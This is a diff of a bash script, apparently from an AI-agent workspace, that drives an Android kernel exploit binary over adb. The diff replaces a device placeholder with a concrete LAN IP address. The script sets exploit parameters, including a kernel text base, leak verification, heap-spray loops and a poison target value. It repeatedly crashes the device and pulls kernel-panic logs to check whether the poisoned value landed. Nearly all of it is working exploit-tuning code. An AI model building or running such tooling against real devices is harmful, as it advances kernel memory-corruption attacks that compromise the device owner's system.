@@ -1,8 +1,8 @@
 #!/bin/bash
 # 扫 G12_BUF_OFF：判据 = KP 里是否出现毒值 0xdeadc0d6 / 崩点是否变化
-ADB="adb -s <dev>:5555"; BIN=/data/deepseek_harness_projects/dsh-go-repos/tmp/root/bin/glf.p49
+ADB="adb -s 192.168.31.142:5555"; BIN=/data/deepseek_harness_projects/dsh-go-repos/tmp/root/bin/glf.p49
 BASE="G12_TEXT_BASE=0xffffff8008080000 G12_LEAK_VERIFY=1 G12_W_TIMEOUT_MS=3000 G12_W_TIMEOUT_ABS=1 G12_RQ_DELAY_MS=50 G12_CLEAN_PS=1 G12_PS_NFDS=320 G12_PS_MARK=1 G12_T2_DELAY=500 G12_TRIG_N=1 G12_PARK_FOREVER=1 G12_NO_EXIT=1 G12_MARK_SD=1 G12_PS_PRIO=110 G12_PS_OWNER_INIT=1 G12_PS_LK_REL=0x18 G12_MC_TARGET_ABS=0xdeadc0de G12_SPRAY_LOOP=3"
-up(){ for i in $(seq 1 70); do timeout 8 $ADB connect <dev>:5555 >/dev/null 2>&1
+up(){ for i in $(seq 1 70); do timeout 8 $ADB connect 192.168.31.142:5555 >/dev/null 2>&1
   U=$(timeout 8 $ADB shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r'); [ -n "$U" ] && [ "$U" -gt 12 ] 2>/dev/null && { echo "$U"; return 0; }; sleep 14; done; return 1; }
 one(){
   local B=$1; local U0; U0=$(up) || { echo "B=$B NO_DEVICE"; return; }
@@ -18,7 +18,7 @@ one(){
   mkdir -p /data/deepseek_harness_projects/dsh-go-repos/tmp/root/kp
   # 等新 KP
   for j in $(seq 1 22); do
-    timeout 8 $ADB connect <dev>:5555 >/dev/null 2>&1
+    timeout 8 $ADB connect 192.168.31.142:5555 >/dev/null 2>&1
     local KN; KN=$(timeout 14 $ADB shell 'ls -t /data/log/dumpstate_lastkmsg_*_KP.log.gz 2>/dev/null|head -1' 2>/dev/null|tr -d '\r')
     if [ -n "$KN" ] && [ "$KN" != "$KP0" ]; then
       timeout 180 $ADB pull "$KN" /data/deepseek_harness_projects/dsh-go-repos/tmp/root/kp/ >/dev/null 2>&1
